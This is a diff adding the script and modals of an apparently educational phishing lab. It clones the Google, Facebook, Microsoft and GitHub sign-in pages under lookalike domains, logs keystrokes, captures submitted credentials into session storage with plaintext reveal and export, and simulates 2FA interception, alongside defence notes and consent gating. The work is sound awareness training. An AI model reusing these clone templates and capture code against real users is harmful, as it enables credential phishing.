+          <i class="fa-solid fa-shield-halved"></i> <strong>Defense note:</strong> TOTP 2FA still protects in most attacks, but can be bypassed by reverse-proxy tools (Evilginx, Modlishka). <strong>Hardware keys (FIDO2) cannot be relayed.</strong>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- Confirm Clear Modal -->
+<div class="modal-overlay hidden" id="confirm-modal" role="dialog" aria-modal="true" aria-label="Confirm clear">
+  <div class="modal-box" style="max-width:340px;">
+    <div class="modal-header">
+      <div class="modal-title">⚠️ Confirm Clear</div>
+      <button class="modal-close" onclick="closeModal('confirm-modal')" aria-label="Close confirm modal"><i class="fa-solid fa-xmark"></i></button>
+    </div>
+    <div class="modal-body" style="text-align:center;">
+      <div style="font-size:2rem; margin-bottom:12px;">🗑️</div>
+      <div style="font-size:0.9rem; color:var(--text-secondary); margin-bottom:20px; line-height:1.6;">Are you sure you want to clear all captured credentials from this session?</div>
+      <div style="display:flex; gap:8px; justify-content:center;">
+        <button class="btn btn-red" onclick="clearCreds()" aria-label="Confirm clear">
+          <i class="fa-solid fa-trash"></i> Yes, Clear All
+        </button>
+        <button class="btn" onclick="closeModal('confirm-modal')" aria-label="Cancel">Cancel</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- FTC Simulate Modal -->
+<div class="modal-overlay hidden" id="ftc-modal" role="dialog" aria-modal="true" aria-label="FTC report simulation">
+  <div class="modal-box" style="max-width:420px;">
+    <div class="modal-header">
+      <div class="modal-title">🏛️ FTC/APWG Report (Simulated)</div>
+      <button class="modal-close" onclick="closeModal('ftc-modal')" aria-label="Close FTC modal"><i class="fa-solid fa-xmark"></i></button>
+    </div>
+    <div class="modal-body">
+      <div class="report-box">
+<span style="color:var(--accent-orange); font-weight:700;">[SIMULATION] Reporting to authorities...</span>
+
+→ Anti-Phishing Working Group (APWG)
+  reportphishing@apwg.org
+  Status: <span style="color:var(--accent-green);">✓ Report submitted (simulated)</span>
+
+→ FTC (reportphishing.gov)
+  Status: <span style="color:var(--accent-green);">✓ Report submitted (simulated)</span>
+
+→ Google Safe Browsing
+  Status: <span style="color:var(--accent-green);">✓ URL flagged (simulated)</span>
+
+→ Domain Registrar Abuse Team
+  Status: <span style="color:var(--accent-orange);">⏳ Awaiting response</span>
+
+Estimated actions:
+<span style="color:var(--accent-green);">✓ Domain added to phishing blocklists
+✓ Browser warning activated (4-6 hrs)
+✓ Hosting provider notified (2-4 hrs)
+✓ Domain suspended (4-24 hrs)</span>
+      </div>
+      <div class="edu-note">
+        In real attacks, reporting to APWG, FTC, and Google Safe Browsing triggers automatic blocklist updates across all major browsers within hours. <strong>Average phishing site lifespan: 4-6 hours after reporting.</strong>
+      </div>
+      <button class="btn" onclick="closeModal('ftc-modal')" style="margin-top:12px; width:100%; justify-content:center;">Close</button>
+    </div>
+  </div>
+</div>
+
+<!-- Educational Tooltip -->
+<div class="edu-tooltip" id="edu-tooltip" role="tooltip"></div>
+
+<!-- ============================================================
+     JAVASCRIPT
+============================================================ -->
+<script>
+'use strict';
+
+// ══════════════════════════════════════════
+// GLOBAL STATE
+// ══════════════════════════════════════════
+let capturedCreds = [];
+let keystrokeLog = [];
+let ksPaused = false;
+let currentTemplate = 'google';
+let timelineRunning = false;
+let timelineInterval = null;
+let showDefenses = false;
+let tooltipTimeout = null;
+
+const TEMPLATES = {
+  google: {
+    name: 'Google',
+    realDomain: 'accounts.google.com',
+    fakeDomain: 'g00gle.com',
+    domainAge: '2 hours',
+    registered: 'Registered 2 hours ago',
+    ssl: 'Self-signed certificate',
+    registrar: 'NameCheap (bulk registrar)',
+    waFake: 'g00gle.com'
+  },
+  facebook: {
+    name: 'Facebook',
+    realDomain: 'facebook.com',
+    fakeDomain: 'faceb00k.com',
+    domainAge: '2 hours',
+    registered: 'Registered 2 hours ago',
+    ssl: "Let's Encrypt (unverified owner)",
+    registrar: 'GoDaddy Registrar LLC',
+    waFake: 'faceb00k.com'
+  },
+  microsoft: {
+    name: 'Microsoft',
+    realDomain: 'login.microsoftonline.com',
+    fakeDomain: 'micros0ft.com',
+    domainAge: 'Yesterday',
+    registered: 'Registered yesterday',
+    ssl: 'Self-signed certificate',
+    registrar: 'PublicDomainRegistry.com',
+    waFake: 'micros0ft.com'
+  },
+  github: {
+    name: 'GitHub',
+    realDomain: 'github.com',
+    fakeDomain: 'githubb.com',
+    domainAge: '5 minutes',
+    registered: 'Registered 5 minutes ago',
+    ssl: 'Self-signed certificate',
+    registrar: 'Porkbun LLC',
+    waFake: 'githubb.com'
+  }
+};
+
+const DOMAIN_INTEL = {
+  google: { domain:'g00gle.com', age:'2 hours (NEW – suspicious)', ssl:"Self-signed (not trusted)", whois:'Privacy protection (owner hidden)', registrar:'NameCheap (bulk registrar)' },
+  facebook: { domain:'faceb00k.com', age:'2 hours (NEW – suspicious)', ssl:"Let's Encrypt (unverified owner)", whois:'Privacy protection (owner hidden)', registrar:'GoDaddy Registrar LLC' },
+  microsoft: { domain:'micros0ft.com', age:'Yesterday (NEW – suspicious)', ssl:"Self-signed (not trusted)", whois:'Privacy protection (owner hidden)', registrar:'PublicDomainRegistry.com' },
+  github: { domain:'githubb.com', age:'5 minutes (BRAND NEW)', ssl:"Self-signed (not trusted)", whois:'Privacy protection (owner hidden)', registrar:'Porkbun LLC' }
+};
+
+const TIMELINE_STEPS = [
+  { time:'00:00', action:'Target identified', detail:'Google login page selected as target', defense:'Use security awareness training to recognize phishing bait.' },
+  { time:'00:30', action:'HTML/CSS copied', detail:'"Save As..." or HTTrack used to mirror the page', defense:'Implement Subresource Integrity (SRI) to detect tampered assets.' },
+  { time:'01:15', action:'Form action modified', detail:'POST action redirected to attacker server', defense:'CSP header blocks external form submissions to unknown domains.' },
+  { time:'02:00', action:'Logo assets downloaded', detail:'Images, fonts, and icons downloaded locally', defense:'Check referrer logs for suspicious asset downloads.' },
+  { time:'02:30', action:'Page deployed on g00gle.com', detail:'VPS hosting + free SSL certificate applied', defense:'Monitor certificate transparency logs for lookalike domains (crt.sh).' },
+  { time:'03:00', action:'Email campaign launched', detail:'10,000 targets emailed via spoofed sender', defense:'Deploy DMARC, SPF, and DKIM to block spoofed emails.' },
+  { time:'03:30', action:'First credential captured!', detail:'Victim clicks link, enters credentials', defense:'Use phishing-resistant FIDO2 hardware keys – cannot be phished.' },
+];
+
+// ══════════════════════════════════════════
+// INITIALIZATION
+// ══════════════════════════════════════════
+document.addEventListener('DOMContentLoaded', function() {
+  checkEnvironment();
+  setupConsent();
+  setupTheme();
+  buildTimelineSteps();
+  loadCredsFromSession();
+  loadDefenseStates();
+});
+
+function checkEnvironment() {
+  const hostname = window.location.hostname;
+  const isLocal = hostname === 'localhost' || hostname === '127.0.0.1' || hostname === '' || window.location.protocol === 'file:';
+  // Also allow github pages for demo purposes (educational hosting)
+  const isGitHubPages = hostname.endsWith('.github.io');
+  if (!isLocal && !isGitHubPages) {
+    document.getElementById('blocked-screen').classList.remove('hidden');
+  }
+}
+
+function setupConsent() {
+  const cb1 = document.getElementById('cb1');
+  const cb2 = document.getElementById('cb2');
+  const cb3 = document.getElementById('cb3');
+  const btn = document.getElementById('enter-lab-btn');
+
+  // Check if already consented this session (we store consent in sessionStorage)
+  if (sessionStorage.getItem('phishlab_consent') === 'true') {
+    document.getElementById('consent-screen').classList.add('hidden');
+    document.getElementById('main-app').classList.add('visible');
+    initLab();
+    return;
+  }
+
+  function updateBtn() {
+    btn.disabled = !(cb1.checked && cb2.checked && cb3.checked);
+  }
+  cb1.addEventListener('change', updateBtn);
+  cb2.addEventListener('change', updateBtn);
+  cb3.addEventListener('change', updateBtn);
+
+  btn.addEventListener('click', function() {
+    document.getElementById('consent-spinner').style.display = 'block';
+    btn.disabled = true;
+    setTimeout(function() {
+      sessionStorage.setItem('phishlab_consent', 'true');
+      document.getElementById('consent-screen').classList.add('hidden');
+      document.getElementById('main-app').classList.add('visible');
+      initLab();
+    }, 800);
+  });
+}
+
+function initLab() {
+  renderTemplate(currentTemplate);
+  updateDomainIntel(currentTemplate);
+  setupWatermark();
+  setupTemplateSelect();
+  setupDomainSelect();
+  setupDiffViewer();
+  setup2FAInputs();
+  applyDefenses();
+}
+
+// ══════════════════════════════════════════
+// THEME
+// ══════════════════════════════════════════
+function setupTheme() {
+  const saved = localStorage.getItem('phishlab_theme') || 'dark';
+  applyTheme(saved);
+  document.getElementById('theme-toggle').addEventListener('click', function() {
+    const current = document.documentElement.getAttribute('data-theme');
+    const next = current === 'dark' ? 'light' : 'dark';
+    applyTheme(next);
+    localStorage.setItem('phishlab_theme', next);
+  });
+}
+function applyTheme(theme) {
+  document.documentElement.setAttribute('data-theme', theme);
+  const icon = document.getElementById('theme-icon');
+  icon.className = theme === 'dark' ? 'fa-solid fa-sun' : 'fa-solid fa-moon';
+}
+
+// ══════════════════════════════════════════
+// WATERMARK
+// ══════════════════════════════════════════
+function setupWatermark() {
+  const bg = document.getElementById('watermark-bg');
+  bg.innerHTML = '';
+  for (let i = 0; i < 20; i++) {
+    const span = document.createElement('span');
+    span.textContent = 'DEMO  PHISHLAB  DEMO  PHISHLAB  DEMO  PHISHLAB  DEMO  PHISHLAB  DEMO  ';
+    bg.appendChild(span);
+  }
+}
+
+// ══════════════════════════════════════════
+// TEMPLATE RENDERING
+// ══════════════════════════════════════════
+function setupTemplateSelect() {
+  document.getElementById('template-select').addEventListener('change', function() {
+    currentTemplate = this.value;
+    renderTemplate(currentTemplate);
+    updateDomainIntel(currentTemplate);
+    updateDiffViewer(currentTemplate);
+    document.getElementById('domain-select').value = currentTemplate;
+    updateDomainIntelPanel(currentTemplate);
+    // Update WebAuthn fake domain
+    const tpl = TEMPLATES[currentTemplate];
+    document.getElementById('wa-fake-domain').textContent = tpl.waFake;
+  });
+}
+
+function renderTemplate(template) {
+  const container = document.getElementById('clone-page-content');
+  container.innerHTML = '';
+  const tpl = TEMPLATES[template];
+
+  let html = '';
+  if (template === 'google') {
+    html = buildGoogleTemplate(tpl);
+  } else if (template === 'facebook') {
+    html = buildFacebookTemplate(tpl);
+  } else if (template === 'microsoft') {
+    html = buildMicrosoftTemplate(tpl);
+  } else if (template === 'github') {
+    html = buildGitHubTemplate(tpl);
+  }
+
+  container.innerHTML = html;
+  attachFormInterceptors();
+  applyDefenses();
+}
+
+function buildGoogleTemplate(tpl) {
+  return `
+  <div class="clone-template">
+    <div class="clone-form-inner">
+      <div class="g-logo">
+        <svg viewBox="0 0 272 92" xmlns="http://www.w3.org/2000/svg">
+          <path d="M115.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18C71.25 34.32 81.24 25 93.5 25s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44S80.99 39.2 80.99 47.18c0 7.9 5.79 13.44 12.51 13.44s12.51-5.55 12.51-13.44z" fill="#EA4335"/>
+          <path d="M163.75 47.18c0 12.77-9.99 22.18-22.25 22.18s-22.25-9.41-22.25-22.18c0-12.85 9.99-22.18 22.25-22.18s22.25 9.32 22.25 22.18zm-9.74 0c0-7.98-5.79-13.44-12.51-13.44s-12.51 5.46-12.51 13.44c0 7.9 5.79 13.44 12.51 13.44s12.51-5.55 12.51-13.44z" fill="#FBBC05"/>
+          <path d="M209.75 26.34v39.82c0 16.38-9.66 23.07-21.08 23.07-10.75 0-17.22-7.19-19.66-13.07l8.48-3.53c1.51 3.61 5.21 7.87 11.17 7.87 7.31 0 11.84-4.51 11.84-13v-3.19h-.34c-2.18 2.69-6.38 5.04-11.68 5.04-11.09 0-21.25-9.66-21.25-22.09 0-12.52 10.16-22.26 21.25-22.26 5.29 0 9.49 2.35 11.68 4.96h.34v-3.61h9.25zm-8.56 20.92c0-7.81-5.21-13.52-11.84-13.52-6.72 0-12.35 5.71-12.35 13.52 0 7.73 5.63 13.36 12.35 13.36 6.63 0 11.84-5.63 11.84-13.36z" fill="#4285F4"/>
+          <path d="M225 3v65h-9.5V3h9.5z" fill="#34A853"/>
+          <path d="M262.02 54.48l7.56 5.04c-2.44 3.61-8.32 9.83-18.48 9.83-12.6 0-22.01-9.74-22.01-22.18 0-13.19 9.49-22.18 20.92-22.18 11.51 0 17.14 9.16 18.98 14.11l1.01 2.52-29.65 12.28c2.27 4.45 5.8 6.72 10.75 6.72 4.96 0 8.4-2.44 10.92-6.14zm-23.27-7.98l19.82-8.23c-1.09-2.77-4.37-4.7-8.23-4.7-4.95 0-11.84 4.37-11.59 12.93z" fill="#EA4335"/>
+          <path d="M35.29 41.41V32h31.96c.31 1.64.47 3.58.47 5.68 0 7.06-1.93 15.79-8.15 22.01-6.05 6.3-13.78 9.66-24.02 9.66C16.32 69.35.36 53.89.36 35.02.36 16.15 16.32.69 35.55.69c10.5 0 17.98 4.12 23.6 9.49l-6.64 6.64c-4.03-3.78-9.49-6.72-16.97-6.72-13.86 0-24.7 11.17-24.7 25.03 0 13.86 10.84 25.03 24.7 25.03 8.99 0 14.11-3.61 17.39-6.89 2.66-2.66 4.41-6.46 5.1-11.65l-22.74.29z" fill="#4285F4"/>
+        </svg>
+      </div>
+      <div class="g-title">Sign in</div>
+      <div class="g-sub">to continue to Gmail</div>
+      <input class="g-input" id="clone-email" type="email" placeholder="[DEMO] email@example.com" autocomplete="username" aria-label="Email or phone">
+      <div class="field-error" id="g-email-err" style="color:#d93025; font-size:0.78rem; display:none; margin-bottom:6px;">Enter an email or phone number</div>
+      <input class="g-input" id="clone-password" type="password" placeholder="[DEMO] Enter password" autocomplete="current-password" aria-label="Password">
+      <div class="field-error" id="g-pass-err" style="color:#d93025; font-size:0.78rem; display:none; margin-bottom:6px;">Enter a password</div>
+      <div class="real-pw-warning" id="real-pw-warning-inner"></div>
+      <div class="g-links">
+        <a class="g-link edu-link" data-edu="In a real attack, 'Forgot password?' might redirect to a convincing password reset clone that also harvests your backup email or phone number." href="#" onclick="return showEduLink(event, this)">Forgot password?</a>
+        <button class="g-btn" onclick="handleFormSubmit(event, 'google')" aria-label="Sign in to Google">Next</button>
+      </div>
+      <div style="margin-top:16px; text-align:left;">
+        <a class="g-link edu-link" data-edu="'Create account' links in phishing pages often lead to more data collection forms, or to the real site to avoid suspicion." href="#" onclick="return showEduLink(event, this)">Create account</a>
+      </div>
+    </div>
+  </div>`;
+}
+
+function buildFacebookTemplate(tpl) {
+  return `
+  <div class="clone-template" style="background:#f0f2f5;">
+    <div class="fb-top">
+      <div class="fb-logo-text">facebook</div>
+      <div class="fb-tagline">Connect with friends and the world around you on Facebook.</div>
+    </div>
+    <div class="fb-box">
+      <input class="fb-input" id="clone-email" type="email" placeholder="[DEMO] Email or phone number" autocomplete="username" aria-label="Email or phone number">
+      <input class="fb-input" id="clone-password" type="password" placeholder="[DEMO] Password" autocomplete="current-password" aria-label="Password">
+      <div class="real-pw-warning" id="real-pw-warning-inner"></div>
+      <button class="fb-btn" onclick="handleFormSubmit(event, 'facebook')" aria-label="Log in to Facebook">Log In</button>
+      <a class="fb-forgot edu-link" data-edu="Password reset flows are commonly cloned to harvest backup emails, phone numbers, and SMS codes – bypassing 2FA." href="#" onclick="return showEduLink(event, this)">Forgotten password?</a>
+      <hr class="fb-divider">
+      <button class="fb-create edu-link" data-edu="'Create account' on phishing pages collects even more personal data – name, birthday, phone number. Attackers sell this data or use it for identity theft." onclick="return showEduLinkBtn(event, this)">Create new account</button>
+    </div>
+    <div style="text-align:center; padding:12px; font-size:0.75rem; color:#606770;">
+      <strong>Create a Page</strong> for a celebrity, brand or business.
+    </div>
+  </div>`;
+}
+
+function buildMicrosoftTemplate(tpl) {
+  return `
+  <div class="clone-template">
+    <div class="ms-wrap">
+      <div class="ms-logo">
+        <div class="ms-logo-squares">
+          <div class="ms-sq" style="background:#f25022;"></div>
+          <div class="ms-sq" style="background:#7fba00;"></div>
+          <div class="ms-sq" style="background:#00a4ef;"></div>
+          <div class="ms-sq" style="background:#ffb900;"></div>
+        </div>
+      </div>
+      <div class="ms-title">Sign in</div>
+      <div class="ms-sub">Use your Microsoft account</div>
+      <input class="ms-input" id="clone-email" type="email" placeholder="[DEMO] Email, phone, or Skype" autocomplete="username" aria-label="Email, phone, or Skype">
+      <input class="ms-input" id="clone-password" type="password" placeholder="[DEMO] Password" autocomplete="current-password" aria-label="Password">
+      <div class="real-pw-warning" id="real-pw-warning-inner"></div>
+      <div class="ms-check-row">
+        <input type="checkbox" id="ms-keep" aria-label="Keep me signed in">
+        <label for="ms-keep">Keep me signed in</label>
+      </div>
+      <div class="ms-links">
+        <a class="ms-link edu-link" data-edu="Microsoft phishing kits often clone the full 'forgot password' flow, capturing your recovery email and backup codes." href="#" onclick="return showEduLink(event, this)">Forgot my password</a>
+        <a class="ms-link edu-link" data-edu="Some MS phishing kits prompt victims to 'sign in with a different account' to extract multiple credential sets." href="#" onclick="return showEduLink(event, this)">Sign in with a different account</a>
+      </div>
+      <button class="ms-btn" onclick="handleFormSubmit(event, 'microsoft')" aria-label="Sign in to Microsoft">Next</button>
+      <div style="clear:both; padding-top:12px;">
+        <a class="ms-link edu-link" data-edu="'No account? Create one!' on phishing pages harvests personal details for identity theft or account takeover." href="#" onclick="return showEduLink(event, this)" style="font-size:0.82rem;">No account? Create one!</a>
+      </div>
+    </div>
+  </div>`;
+}
+
+function buildGitHubTemplate(tpl) {
+  return `
+  <div class="clone-template" style="background:#f6f8fa;">
+    <div style="padding:16px 20px; text-align:center; border-bottom:1px solid #d0d7de;">
+      <div class="gh-logo">
+        <svg height="32" viewBox="0 0 16 16" width="32" fill="#24292f">
+          <path d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"/>
+        </svg>
+      </div>
+      <div class="gh-title">Sign in to GitHub</div>
+    </div>
+    <div class="gh-inner">
+      <label class="gh-label" for="clone-email">Username or email address</label>
+      <input class="gh-input" id="clone-email" type="text" placeholder="[DEMO] username or email" autocomplete="username" aria-label="Username or email">
+      <label class="gh-label" for="clone-password">Password</label>
+      <input class="gh-input" id="clone-password" type="password" placeholder="[DEMO] password" autocomplete="current-password" aria-label="Password">
+      <div class="real-pw-warning" id="real-pw-warning-inner"></div>
+      <button class="gh-btn" onclick="handleFormSubmit(event, 'github')" aria-label="Sign in to GitHub">Sign in</button>
+      <div>
+        <a class="gh-link edu-link" data-edu="GitHub phishing targets developers to steal API tokens, SSH keys, and source code access. Extremely high-value targets." href="#" onclick="return showEduLink(event, this)">Forgot password?</a>
+      </div>
+      <hr class="gh-divider">
+      <div style="text-align:center;">
+        <a class="gh-link edu-link" data-edu="Account creation on phishing pages captures names, emails, and passwords attackers then try against other services (credential stuffing)." href="#" onclick="return showEduLink(event, this)">Create an account</a>
+      </div>
+    </div>
+    <div class="gh-footer">
+      <a class="gh-link edu-link" data-edu="All footer links on phishing pages are either dead or redirect to the real site to avoid suspicion." href="#" onclick="return showEduLink(event, this)" style="margin:0 8px;">Terms</a>
+      <a class="gh-link edu-link" data-edu="Privacy policies on phishing pages are meaningless – attackers have no legal obligation." href="#" onclick="return showEduLink(event, this)" style="margin:0 8px;">Privacy</a>
+      <a class="gh-link edu-link" data-edu="Help links often redirect to the real site to prevent victims from noticing inconsistencies." href="#" onclick="return showEduLink(event, this)" style="margin:0 8px;">Security</a>
+    </div>
+  </div>`;
+}
+
+// ══════════════════════════════════════════
+// FORM INTERCEPT & KEYSTROKE LOGGING
+// ══════════════════════════════════════════
+function attachFormInterceptors() {
+  setTimeout(() => {
+    const emailField = document.getElementById('clone-email');
+    const passField = document.getElementById('clone-password');
+    if (!emailField || !passField) return;
+
+    emailField.addEventListener('input', (e) => {
+      if (!ksPaused) {
+        const now = new Date();
+        const ts = formatTimestamp(now);
+        const char = e.target.value.slice(-1);
+        if (char) addKeystrokeEntry(ts, 'email field', char, false);
+      }
+      checkRealPassword(e.target.value, false);
+    });
+
+    passField.addEventListener('input', (e) => {
+      if (!ksPaused) {
+        const now = new Date();
+        const ts = formatTimestamp(now);
+        const len = e.target.value.length;
+        addKeystrokeEntry(ts, 'password field', '•'.repeat(len), true, len);
+      }
+      checkRealPassword(e.target.value, true);
+    });
+  }, 100);
+}
+
+function formatTimestamp(date) {
+  const h = String(date.getHours()).padStart(2, '0');
+  const m = String(date.getMinutes()).padStart(2, '0');
+  const s = String(date.getSeconds()).padStart(2, '0');
+  const ms = String(date.getMilliseconds()).padStart(3, '0');
+  return `${h}:${m}:${s}.${ms}`;
+}
+
+function addKeystrokeEntry(ts, field, char, isPass, len) {
+  const log = document.getElementById('keystroke-log');
+
+  // Remove placeholder
+  const placeholder = log.querySelector('.ks-entry[style*="font-style: italic"]') || log.querySelector('.ks-entry[style*="font-style:italic"]');
+  if (placeholder) placeholder.remove();
+
+  // Limit to 50
+  if (keystrokeLog.length >= 50) {
+    keystrokeLog.shift();
+    if (log.firstChild) log.removeChild(log.firstChild);
+  }
+
+  const entry = document.createElement('div');
+  entry.className = 'ks-entry';
+
+  if (isPass) {
+    entry.innerHTML = `<span class="ks-time">[${ts}]</span> <span class="ks-field-pass">password field:</span> <span class="ks-char">${char} (${len} char${len !== 1 ? 's' : ''})</span>`;
+  } else {
+    entry.innerHTML = `<span class="ks-time">[${ts}]</span> <span class="ks-field-email">email field:</span> <span class="ks-char">'${escapeHtml(char)}'</span>`;
+  }
+
+  log.appendChild(entry);
+  log.scrollTop = log.scrollHeight;
+  keystrokeLog.push({ ts, field, char, isPass });
+}
+
+function toggleKsPause() {
+  ksPaused = !ksPaused;
+  const btn = document.getElementById('pause-ks-btn');
+  const badge = document.getElementById('ks-paused-badge');
+  if (ksPaused) {
+    btn.innerHTML = '<i class="fa-solid fa-play"></i> Resume';
+    btn.className = 'btn btn-green';
+    badge.style.display = 'flex';
+  } else {
+    btn.innerHTML = '<i class="fa-solid fa-pause"></i> Pause';
+    btn.className = 'btn btn-orange';
+    badge.style.display = 'none';
+  }
+}
+
+function clearKsLog() {
+  keystrokeLog = [];
+  ksPaused = false;
+  const btn = document.getElementById('pause-ks-btn');
+  btn.innerHTML = '<i class="fa-solid fa-pause"></i> Pause';
+  btn.className = 'btn btn-orange';
+  document.getElementById('ks-paused-badge').style.display = 'none';
+  document.getElementById('keystroke-log').innerHTML = '<div class="ks-entry" style="color:var(--text-muted); font-style:italic;">// Waiting for keystrokes...</div>';
+}
+
+// ══════════════════════════════════════════
+// FORM SUBMIT HANDLER
+// ══════════════════════════════════════════
+function handleFormSubmit(event, template) {
+  event.preventDefault();
+  event.stopPropagation();
+
+  const emailField = document.getElementById('clone-email');
+  const passField = document.getElementById('clone-password');
+  const email = emailField ? emailField.value.trim() : '';
+  const pass = passField ? passField.value : '';
+
+  // Validation
+  const fieldError = document.getElementById('field-error');
+  if (!email || !pass) {
+    fieldError.style.display = 'block';
+    setTimeout(() => { fieldError.style.display = 'none'; }, 3000);
+    return;
+  }
+  fieldError.style.display = 'none';
+
+  // Capture credential
+  const now = new Date();
+  const cred = {
+    id: Date.now(),
+    timestamp: now.toLocaleTimeString() + '.' + String(now.getMilliseconds()).padStart(3,'0'),
+    fullTimestamp: now.toISOString(),
+    template: TEMPLATES[template].name,
+    email: email,
+    password: pass,
+    domain: TEMPLATES[template].fakeDomain
+  };
+
+  capturedCreds.push(cred);
+  saveCredsToSession();
+  renderCredsTable();
+  showToast(`✅ Credential captured from ${TEMPLATES[template].name} clone`);
+
+  // Check 2FA toggle
+  const toggle2FA = document.getElementById('toggle-2fa');
+  if (toggle2FA && toggle2FA.checked) {
+    openModal('twofa-modal');
+    document.getElementById('twofa-sub').innerHTML = `Attacker intercepted your ${TEMPLATES[template].name} password.<br>Now requesting your 2FA code...<br><small style="color:var(--accent-orange);">⚠️ Evilginx-style proxies can relay this in real-time!</small>`;
+  }
+
+  return false;
+}
+
+// ══════════════════════════════════════════
+// CREDENTIALS TABLE
+// ══════════════════════════════════════════
+function renderCredsTable() {
+  const tbody = document.getElementById('creds-tbody');
+  const count = document.getElementById('creds-count');
+  count.textContent = capturedCreds.length;
+
+  if (capturedCreds.length === 0) {
+    tbody.innerHTML = '<tr><td colspan="5"><div class="creds-empty"><i class="fa-solid fa-inbox"></i><br>No credentials captured yet.<br>Try submitting a form above.</div></td></tr>';
+    return;
+  }
+
+  tbody.innerHTML = capturedCreds.map((cred, idx) => `
+    <tr>
+      <td class="td-time">${cred.timestamp}</td>
+      <td class="td-template">${cred.template}</td>
+      <td class="td-email" title="${escapeHtml(cred.email)}">${escapeHtml(cred.email.length > 14 ? cred.email.substring(0,14)+'…' : cred.email)}</td>
+      <td class="td-pass" id="pass-cell-${idx}" title="Click Reveal to see password">••••••••</td>
+      <td style="white-space:nowrap;">
+        <button class="btn btn-orange" style="padding:3px 8px; font-size:0.68rem;" onclick="revealPass(${idx})" aria-label="Reveal password temporarily">
+          <i class="fa-solid fa-eye"></i>
+        </button>
+        <button class="btn btn-blue" style="padding:3px 8px; font-size:0.68rem; margin-left:2px;" onclick="openReportModal(${idx})" aria-label="Report this phishing attempt">
+          <i class="fa-solid fa-flag"></i>
+        </button>
+      </td>
+    </tr>
+  `).join('');
+}
+
+function revealPass(idx) {
+  const cell = document.getElementById(`pass-cell-${idx}`);
+  if (!cell) return;
+  const cred = capturedCreds[idx];
+  cell.textContent = cred.password;
+  cell.style.color = 'var(--accent-red)';
+  showToast('👁️ In a real attack, attacker sees plaintext password', 'orange');
+  setTimeout(() => {
+    cell.textContent = '••••••••';
+    cell.style.color = '';
+  }, 3000);
+}
+
+function saveCredsToSession() {
+  try {
+    sessionStorage.setItem('phishlab_creds', JSON.stringify(capturedCreds));
+  } catch(e) {
+    // SessionStorage full – remove oldest
+    if (capturedCreds.length > 1) {
+      capturedCreds.shift();
+      saveCredsToSession();
+    }
+  }
+}
+
+function loadCredsFromSession() {
+  try {
+    const stored = sessionStorage.getItem('phishlab_creds');
+    if (stored) {
+      capturedCreds = JSON.parse(stored);
+      renderCredsTable();
+    }
+  } catch(e) { capturedCreds = []; }
+}
+
+function clearCredsConfirm() { openModal('confirm-modal'); }
+
+function clearCreds() {
+  capturedCreds = [];
+  sessionStorage.removeItem('phishlab_creds');
+  renderCredsTable();
+  closeModal('confirm-modal');
+  showToast('🗑️ All credentials cleared from session');
+}
+
+function exportJSON() {
+  if (capturedCreds.length === 0) {
+    showToast('No credentials to export', 'orange');
+    return;
+  }
+  const exportData = {
+    exported_at: new Date().toISOString(),
+    lab: 'PhishLab Educational Demo',
+    warning: 'FOR EDUCATIONAL PURPOSES ONLY – Data was simulated in a browser lab environment',
+    credentials: capturedCreds.map(c => ({
+      timestamp: c.fullTimestamp,
+      template: c.template,
+      fake_domain: c.domain,
+      email_username: c.email,
+      password_length: c.password.length,
+      password_masked: '•'.repeat(c.password.length),
+      password_plaintext: c.password
+    }))
+  };
+  const blob = new Blob([JSON.stringify(exportData, null, 2)], {type: 'application/json'});
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = `phishlab-session-${Date.now()}.json`;
+  a.click();
+  URL.revokeObjectURL(url);
+  showToast('📥 JSON exported for lab analysis');
+}
+
+// ══════════════════════════════════════════
+// REAL PASSWORD WARNING
+// ══════════════════════════════════════════
+function checkRealPassword(val, isPass) {
+  const warning = document.getElementById('real-pw-warning');
+  const warningInner = document.getElementById('real-pw-warning-inner');
+  if (!isPass || !val) return;
+  const isStrong = /[A-Z]/.test(val) && /[a-z]/.test(val) && /[0-9]/.test(val) && val.length >= 8;
+  const isCommon = ['password', '123456', 'qwerty', 'letmein', 'admin'].some(p => val.toLowerCase().includes(p));
+  if (isStrong && !isCommon) {
+    const msg = '⚠️ LAB USE ONLY – This looks like a real password. Never enter real credentials in phishing labs.';
+    if (warning) { warning.textContent = msg; warning.style.display = 'block'; }
+    if (warningInner) { warningInner.textContent = msg; warningInner.style.display = 'block'; }
+  } else {
+    if (warning) warning.style.display = 'none';
+    if (warningInner) warningInner.style.display = 'none';
+  }
+}
+
+// ══════════════════════════════════════════
+// DIFF VIEWER
+// ══════════════════════════════════════════
+function setupDiffViewer() {
+  document.getElementById('diff-btn').addEventListener('click', function() {
+    const viewer = document.getElementById('diff-viewer');
+    const isOpen = viewer.classList.toggle('open');
+    this.innerHTML = isOpen
+      ? '<i class="fa-solid fa-code-compare"></i> Hide Diff'
+      : '<i class="fa-solid fa-code-compare"></i> Show Diff';
+    this.className = isOpen ? 'btn btn-orange' : 'btn btn-blue';
+    updateDiffViewer(currentTemplate);
+  });
+}
+
+function updateDiffViewer(template) {
+  const tpl = TEMPLATES[template];
+  const el = (id) => document.getElementById(id);
+  if (el('diff-real-url')) el('diff-real-url').textContent = tpl.realDomain;
+  if (el('diff-fake-url')) el('diff-fake-url').textContent = tpl.fakeDomain;
+  if (el('diff-fake-url2')) el('diff-fake-url2').textContent = tpl.fakeDomain;
+  if (el('diff-fake-action')) el('diff-fake-action').textContent = `POST http://${tpl.fakeDomain}/collect`;
+}
+
+// ══════════════════════════════════════════
